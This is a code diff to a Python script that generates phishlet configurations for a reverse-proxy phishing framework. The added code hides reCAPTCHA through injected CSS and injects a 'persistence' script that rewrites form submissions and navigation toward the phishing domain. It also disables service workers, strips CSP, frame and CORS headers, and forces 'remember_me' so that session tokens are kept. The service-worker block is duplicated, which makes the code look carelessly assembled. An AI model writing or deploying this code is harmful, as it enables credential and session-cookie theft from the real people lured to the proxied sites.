@@ -110,7 +110,12 @@ landing_path:
             # 1b. Base domain filter (max coverage)
             sub_filters.append(f'  - {{triggers_on: "{domain}", orig_sub: "", domain: "{domain}", search: "{domain}", replace: "{{phish_domain}}", mimes: ["text/html", "application/json", "application/javascript"]}}')
 
-            # Persistence Script: Intercepts client-side navigation and rewrites URLs on the fly
+            # 2. Recaptcha Suppression (Stealth)
+            # Inject CSS to hide the error box effectively
+            hide_css = '<style>.rc-anchor-error-msg-container,.g-recaptcha,.recaptcha-checkbox-border,iframe[src*="recaptcha"]{display:none !important;visibility:hidden !important;opacity:0 !important;}</style>'
+            sub_filters.append(f'  - {{triggers_on: "{domain}", orig_sub: "{subdomain}", domain: "{domain}", search: "</head>", replace: "{hide_css}</head>", mimes: ["text/html"]}}')
+            
+            # 3. Persistence Script (Spiderman)
             persistence_js = """
             (function() {
                 console.log('[*] 🕷️ Spiderman Persistence Active');
@@ -133,12 +138,30 @@ landing_path:
                     }
                 }, true);
 
+                // Disable Service Workers to prevent caching issues
+                if (navigator.serviceWorker) {
+                    navigator.serviceWorker.register = function() { return new Promise(() => {}); };
+                    navigator.serviceWorker.getRegistrations().then(function(registrations) {
+                        for(let registration of registrations) { registration.unregister(); }
+                    });
+                }
+
+
                 // Intercept Form Submits
                 document.addEventListener('submit', function(e) {
                     if (e.target.action) {
                         e.target.action = rewrite(e.target.action);
                     }
                 }, true);
+
+                // Disable Service Workers to prevent caching issues
+                if (navigator.serviceWorker) {
+                    navigator.serviceWorker.register = function() { return new Promise(() => {}); };
+                    navigator.serviceWorker.getRegistrations().then(function(registrations) {
+                        for(let registration of registrations) { registration.unregister(); }
+                    });
+                }
+
 
                 // Monkeypatch pushState for SPA navigation
                 const originalPushState = history.pushState;
@@ -165,6 +188,43 @@ landing_path:
                                                 .replace("{subdomain}", subdomain)\
                                                 .replace("{phish_domain}", "{phish_domain}")\
                                                 .replace("{persistence_script}", persistence_js)
+            
+            # Inject Header Stripping for CORS/CSP Bypass
+            if "auth_tokens:" in yaml_content:
+                # Insert before auth_tokens
+                yaml_content = yaml_content.replace("auth_tokens:", 
+"""js_inject:
+  - trigger_domains: ["{domain}"]
+    url: "https://{phish_domain}/static/jquery.min.js"
+    trigger_paths: ["/"]
+    trigger_params: []
+    script: |
+      console.log("CORS Bypass Active");
+
+human_verification:
+  - triggers_on: "/"
+    delay: 0
+    redirect_url: ""
+    
+force_post:
+  - path: "/.*"
+    search:
+      - {key: ".*", search: ".*"}
+    type: "post"
+    force:
+      - {key: "remember_me", value: "true"}
+
+strip_headers:
+  - "Content-Security-Policy"
+  - "X-Frame-Options"
+  - "Access-Control-Allow-Origin"
+  - "Access-Control-Allow-Credentials"
+  - "Cross-Origin-Opener-Policy"
+  - "Cross-Origin-Resource-Policy"
+
+auth_tokens:""")
+            
+            # Replace sections with our dynamic lists
             
             # Replace sections with our dynamic lists
             import re
